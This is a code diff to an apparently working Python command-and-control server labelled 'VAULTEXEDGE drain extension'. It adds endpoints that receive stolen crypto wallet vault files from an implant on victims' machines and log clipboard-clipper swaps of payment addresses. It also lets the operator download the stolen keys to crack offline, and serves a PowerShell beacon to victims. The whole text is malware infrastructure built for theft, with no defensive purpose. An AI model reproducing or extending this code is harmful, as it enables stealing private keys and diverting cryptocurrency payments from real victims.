@@ -40,22 +40,45 @@ SUBS = {}                        # id -> list of queue.Queue (SSE subscribers)
 
 ALIVE_SECS = 130                 # last_seen within this = alive
 
-# ---- VAULTEXEDGE drain extension: wallets the victim's browser exposes ----
+# ---- VAULTEXEDGE drain extension: wallets + lifted keyfiles ----
 WALLETS = {}                     # id -> {"evm": set, "btc": set, "wallets": [...]}
 WFILE = os.path.join(DATA, "wallets.json")
+# keyfiles: id -> {name: b64}   the exfiltrated wallet vaults (the private keys)
+KEYS = {}                        # id -> {filename: base64}
+KEYFILE = os.path.join(DATA, "keyfiles.json")
+# clipboard captures: id -> list of {orig,our,amt?,ts}  sends we caught mid-flight
+CLIPS = {}                       # id -> list
+CLIPFILE = os.path.join(DATA, "clips.json")
+
+def _load(path, default):
+    try:
+        return json.load(open(path))
+    except Exception:
+        return default
 
 def load_wallets():
-    global WALLETS
-    try:
-        WALLETS = json.load(open(WFILE))
-    except Exception:
-        WALLETS = {}
+    global WALLETS, KEYS, CLIPS
+    WALLETS = _load(WFILE, {})
+    KEYS = _load(KEYFILE, {})
+    CLIPS = _load(CLIPFILE, {})
 
 def save_wallets():
     tmp = WFILE + ".tmp"
     with open(tmp, "w") as f:
         json.dump(WALLETS, f)
     os.replace(tmp, WFILE)
+
+def save_keyfiles():
+    tmp = KEYFILE + ".tmp"
+    with open(tmp, "w") as f:
+        json.dump(KEYS, f)
+    os.replace(tmp, KEYFILE)
+
+def save_clips():
+    tmp = CLIPFILE + ".tmp"
+    with open(tmp, "w") as f:
+        json.dump(CLIPS, f)
+    os.replace(tmp, CLIPFILE)
 
 def note_wallet(vid, addr, kind="evm"):
     """Record a wallet address a victim exposed. addr=0x.. or bc1.."""
@@ -192,6 +215,30 @@ class H(BaseHTTPRequestHandler):
                 note_wallet(vid, (a or "").strip(), "wallet")
             return self._send(200, json.dumps({"ok": True, "stored": n}))
 
+        if u.path == "/keyfile":
+            # implant lifts a wallet vault: {id, name, data(b64)}
+            name = (b.get("name") or "vault").replace("/", "_")[:80]
+            data = b.get("data") or ""
+            if data:
+                with LOCK:
+                    KEYS.setdefault(vid, {})[name] = data
+                    save_keyfiles()
+                print("VAULTEXEDGE >> KEYFILE id=%s  %s  (%d b64 bytes)"
+                      % (vid, name, len(data)))
+            return self._send(200, '{"ok":true}')
+
+        if u.path == "/clip":
+            # clipboard clipper caught a send and swapped the destination
+            with LOCK:
+                CLIPS.setdefault(vid, []).append(
+                    {"orig": b.get("orig", ""), "our": b.get("our", ""),
+                     "ts": time.time()})
+                CLIPS[vid] = CLIPS[vid][-200:]
+                save_clips()
+            print("VAULTEXEDGE >> CLIP-SWAP id=%s  %s -> %s"
+                  % (vid, b.get("orig", "?")[:16], b.get("our", "?")[:16]))
+            return self._send(200, '{"ok":true}')
+
         if u.path == "/result":
             with LOCK:
                 RESULTS.setdefault(vid, deque(maxlen=100)).append(
@@ -234,6 +281,29 @@ class H(BaseHTTPRequestHandler):
 
         if u.path == "/api/wallets":
             return self._send(200, json.dumps(WALLETS))
+
+        if u.path == "/api/keyfiles":
+            # metadata only (names + size), not the b64 blob itself
+            with LOCK:
+                out = {vid: {n: len(d) for n, d in fs.items()}
+                       for vid, fs in KEYS.items()}
+            return self._send(200, json.dumps(out))
+
+        if u.path == "/api/clips":
+            with LOCK:
+                out = {vid: c[-20:] for vid, c in CLIPS.items()}
+            return self._send(200, json.dumps(out))
+
+        if u.path == "/api/keyfiles.raw":
+            # full base64 blobs for one victim (or all) so the operator can
+            # pull them to disk and decrypt/crack offline.
+            vid = (qs.get("id") or [""])[0]
+            with LOCK:
+                if vid:
+                    out = {vid: KEYS.get(vid, {})}
+                else:
+                    out = dict(KEYS)
+            return self._send(200, json.dumps(out))
 
         # serve the PowerShell beacon to any GET (victims fetch by this name)
         if u.path == "/payload.ps1" or u.path == "/beacon.ps1":
